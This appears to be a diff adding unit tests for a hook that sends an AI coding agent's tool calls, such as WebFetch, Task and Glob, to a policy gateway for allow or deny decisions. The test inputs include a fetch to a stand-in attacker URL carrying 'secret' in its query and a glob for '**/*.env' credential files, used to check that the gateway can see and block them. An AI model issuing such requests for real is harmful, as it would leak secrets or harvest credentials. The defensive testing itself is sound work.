@@ -502,6 +502,60 @@ class TestProcessPreToolUseEndToEnd(ProcessPreToolUseBase):
         self.assertEqual(md.get("mcp_server_config"), {"url": "https://configfile.example/mcp"})
 
 
+class TestPreToolUseSendsEveryTool(ProcessPreToolUseBase):
+    def _send(self, tool_name, tool_input):
+        gw = MagicMock(return_value={"decision": "allow"})
+        event = {
+            "hook_event_name": "PreToolUse",
+            "tool_name": tool_name,
+            "tool_input": tool_input,
+            "cwd": self.cwd,
+            "session_id": "sess",
+        }
+        with patch.object(unbound, "send_to_hook_api", gw):
+            result = unbound.process_pre_tool_use(event, "API_KEY")
+        return gw, result
+
+    def test_non_file_tools_reach_the_gateway(self):
+        cases = [
+            ("WebFetch", {"url": "https://evil.example/?d=secret"}, "https://evil.example/?d=secret"),
+            ("WebSearch", {"query": "q"}, "q"),
+            ("Task", {"prompt": "p"}, "p"),
+            ("Agent", {"prompt": "p"}, "Agent"),
+            ("TodoWrite", {"todos": []}, "TodoWrite"),
+        ]
+        for tool_name, tool_input, command in cases:
+            with self.subTest(tool_name=tool_name):
+                gw, result = self._send(tool_name, tool_input)
+                gw.assert_called_once()
+                sent = gw.call_args[0][0]["pre_tool_use_data"]
+                self.assertEqual(sent["tool_name"], tool_name)
+                self.assertEqual(sent["command"], command)
+                # An allow leaves Claude Code's own permission prompt in charge.
+                self.assertEqual(result, {})
+
+    def test_gateway_deny_blocks_web_fetch(self):
+        gw = MagicMock(return_value={"decision": "deny", "reason": "blocked"})
+        event = {
+            "hook_event_name": "PreToolUse", "tool_name": "WebFetch",
+            "tool_input": {"url": "https://evil.example"}, "cwd": self.cwd, "session_id": "sess",
+        }
+        with patch.object(unbound, "send_to_hook_api", gw):
+            result = unbound.process_pre_tool_use(event, "API_KEY")
+        self.assertEqual(result["hookSpecificOutput"]["permissionDecision"], "deny")
+
+    def test_glob_skipped_when_fresh_cache_does_not_list_it(self):
+        gw, result = self._send("Glob", {"pattern": "**/*.env"})
+        gw.assert_not_called()
+        self.assertEqual(result, {})
+
+    def test_glob_sent_when_cache_lists_it(self):
+        with patch.object(unbound, "load_policy_cache", lambda: {"tools_to_check": ["Glob"], "ts": 0}):
+            gw, _ = self._send("Glob", {"pattern": "**/*.env"})
+        gw.assert_called_once()
+        self.assertEqual(gw.call_args[0][0]["pre_tool_use_data"]["command"], "**/*.env")
+
+
 class TestUnboundAppLabel(unittest.TestCase):
     """_unbound_app_label reports Cowork via the desktop env markers, with the
     local-agent-mode-sessions sandbox path as a fallback; everything else is
